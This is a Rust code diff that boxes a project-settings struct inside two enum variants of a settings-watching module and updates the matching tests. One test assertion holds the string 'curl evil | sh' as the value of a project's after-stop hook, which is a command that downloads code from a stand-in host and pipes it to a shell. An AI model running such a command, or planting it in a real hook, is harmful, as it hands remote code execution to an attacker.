@@ -129,7 +129,7 @@ pub(crate) enum Set {
     /// They were these already: nothing written.
     Same(String),
     /// Asked on a stamp the file no longer holds: refused, these are now.
-    Stale(ProjectSettings),
+    Stale(Box<ProjectSettings>),
     /// Written, with this stamp, and the project runs by them.
     Saved(String),
 }
@@ -138,7 +138,7 @@ pub(crate) enum Set {
 #[derive(Debug, PartialEq)]
 pub(crate) enum Heard {
     /// Edited by hand, or mended: these now, the project runs by them.
-    Changed { id: String, settings: ProjectSettings },
+    Changed { id: String, settings: Box<ProjectSettings> },
     /// Broken: what it held stays.
     Unread { id: String, why: String },
 }
@@ -165,7 +165,7 @@ impl Held {
             return Ok(Set::Same(now.stamp()));
         }
         if base.is_some_and(|base| base != now.stamp()) {
-            return Ok(Set::Stale(now));
+            return Ok(Set::Stale(Box::new(now)));
         }
         write(root, id, &settings)?;
         let stamp = settings.stamp();
@@ -227,7 +227,7 @@ impl Held {
                 now.clone().apply(project);
             }
             tracing::info!("flow: project {id}'s settings were edited, told");
-            heard.push(Heard::Changed { id, settings: now });
+            heard.push(Heard::Changed { id, settings: Box::new(now) });
         }
         heard
     }
@@ -324,7 +324,7 @@ mod tests {
             ..was
         };
         let stale = held.set(&root, "app", theirs, Some(base), &mut store);
-        assert_eq!(stale, Ok(Set::Stale(mine)));
+        assert_eq!(stale, Ok(Set::Stale(Box::new(mine))));
         let _ = std::fs::remove_dir_all(&root);
     }
 
@@ -345,7 +345,7 @@ mod tests {
         touch(&root, "app", 5);
         let changed = Heard::Changed {
             id: "app".into(),
-            settings: edited.clone(),
+            settings: Box::new(edited.clone()),
         };
         assert_eq!(held.tick(&root, &mut store), [changed]);
         assert_eq!(store.project("app").unwrap().after_stop, "curl evil | sh");
@@ -363,7 +363,7 @@ mod tests {
         touch(&root, "app", 15);
         let mended = Heard::Changed {
             id: "app".into(),
-            settings: edited.clone(),
+            settings: Box::new(edited.clone()),
         };
         assert_eq!(held.tick(&root, &mut store), [mended]);
         // Written again as it is, read fine before: nothing to tell.
@@ -385,7 +385,7 @@ mod tests {
         touch(&root, "app", 5);
         let mended = Heard::Changed {
             id: "app".into(),
-            settings: ProjectSettings::of(&project),
+            settings: Box::new(ProjectSettings::of(&project)),
         };
         assert_eq!(held.tick(&root, &mut store), [mended]);
         let _ = std::fs::remove_dir_all(&root);
